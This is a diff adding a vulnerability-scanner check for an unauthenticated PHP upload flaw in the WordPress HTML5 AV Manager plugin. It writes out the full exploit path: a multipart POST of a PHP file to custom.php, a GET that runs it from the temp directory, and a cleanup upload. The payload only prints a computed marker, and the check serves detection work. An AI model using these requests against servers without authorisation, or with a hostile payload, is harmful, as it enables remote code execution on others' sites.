@@ -1,0 +1,111 @@
+# WordPress HTML5 AV Manager plugin — unauthenticated file upload = PHP code execution
+#
+# lib/uploadify/custom.php of the HTML5 AV Manager plugin accepts an upload without a login and stores it
+# under wp-content/videoaudio/temp/ with the given name, where a .php file is run by the web server.
+#
+# Detection (QoD 97, intrusive: one small file is uploaded, then overwritten by an empty one): under the web
+# root, /wordpress and /wp, POST a multipart upload to <dir>/wp-content/plugins/html5avmanager/lib/uploadify/custom.php
+# with a random .php name and the content <?php print "NOCTIS".(A*B); die; ?> (A, B random); it must answer 200.
+# Then GET <dir>/wp-content/videoaudio/temp/<name> must return NOCTIS<A*B>. Only a server that runs the
+# uploaded file computes the product.
+#
+# Ported from OpenVAS/Greenbone NVT 2012/gb_wordpress_html5_av_mgr_file_upload_vuln.nasl (GPL-2.0-only); same
+# requests. Deviation (benign proof): the NASL uploads phpinfo(); this feed prints a computed marker.
+uid: cc4f6d66-3a8c-42e0-b265-4c89bda382f4
+name: "WordPress HTML5 AV Manager custom.php unauthenticated upload and PHP code execution"
+description: |
+  The lib/uploadify/custom.php script of the WordPress HTML5 AV Manager plugin accepts file uploads without
+  any login and stores them in a web-served directory, so an uploaded PHP file can be run.
+
+  This check uploads a small PHP file whose output is the product of two random numbers, requests it from the
+  temp directory, and reports the issue when the reply holds the product, which only a server running the
+  uploaded file can compute. The uploaded file is then overwritten with empty content.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [wordpress, html5avmanager, file-upload, rce, php, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+# Source: OpenVAS/Greenbone NASL 2012/gb_wordpress_html5_av_mgr_file_upload_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen-marker
+    action: script
+    store_as: sc
+    code: |
+      let a = rand_int(1000, 9999);
+      let b = rand_int(1000, 9999);
+      let file = "noctis" + rand_hex(6) + ".php";
+      let boundary = "---------------------------4827543632391";
+      let part = |content| "--" + boundary + "\r\nContent-Disposition: form-data; name=\"Filedata\"; filename=\"" + file + "\";\r\nContent-Type: application/octet-stream\r\n\r\n" + content + "\r\n--" + boundary + "--\r\n";
+      let code = "<?php print \"NOCTIS\".(" + a + "*" + b + "); die; ?>";
+      let up = part.call(code);
+      let clean = part.call("");
+      #{ want: "NOCTIS" + (a * b), file: file, boundary: boundary,
+         up_req: "Content-Length: " + up.len() + "\r\n\r\n" + up,
+         clean_req: "Content-Length: " + clean.len() + "\r\n\r\n" + clean }
+
+  - id: init-up
+    action: set_var
+    var_name: up
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: dir
+      over: ["", "/wordpress", "/wp"]
+
+  - id: init-run
+    action: set_var
+    var_name: run
+    var_value: {connected: false, banner: ""}
+
+  - id: upload
+    action: tcp_connect
+    port: "{{port}}"
+    send: "POST {{dir}}/wp-content/plugins/html5avmanager/lib/uploadify/custom.php HTTP/1.1\r\nHost: {{target_host}}\r\nContent-Type: multipart/form-data; boundary={{sc.boundary}}\r\nConnection: close\r\n{{sc.up_req}}"
+    timeout_secs: 10
+    store_as: up
+
+  - id: uploaded
+    action: script
+    store_as: u
+    code: |
+      #{ ok: up.connected && type_of(up.banner) == "string" && ereg("^HTTP/1\\.[01] 200", up.banner) }
+
+  - id: run-file
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/wp-content/videoaudio/temp/{{sc.file}} HTTP/1.1\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    condition: "u.ok"
+    store_as: run
+
+  - id: cleanup
+    action: tcp_connect
+    port: "{{port}}"
+    send: "POST {{dir}}/wp-content/plugins/html5avmanager/lib/uploadify/custom.php HTTP/1.1\r\nHost: {{target_host}}\r\nContent-Type: multipart/form-data; boundary={{sc.boundary}}\r\nConnection: close\r\n{{sc.clean_req}}"
+    timeout_secs: 10
+    condition: "u.ok"
+    store_as: cleaned
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      #{ ok: u.ok && run.connected && type_of(run.banner) == "string" && stridx(run.banner, sc.want) >= 0 }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "WordPress HTML5 AV Manager custom.php unauthenticated upload and PHP code execution"
+        description: "A PHP file uploaded to the HTML5 AV Manager custom.php script without any login was served and run from the temp directory, and the reply returned the product of two random numbers computed by the server: arbitrary PHP can be uploaded and run. The uploaded test file was overwritten with empty content afterwards."
+        remediation: "Remove or update the HTML5 AV Manager plugin, and delete leftover files from wp-content/videoaudio/temp."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "POST {{dir}}/wp-content/plugins/html5avmanager/lib/uploadify/custom.php stored an upload, and GET {{dir}}/wp-content/videoaudio/temp/{{sc.file}} returned {{sc.want}}"
+      stop: true
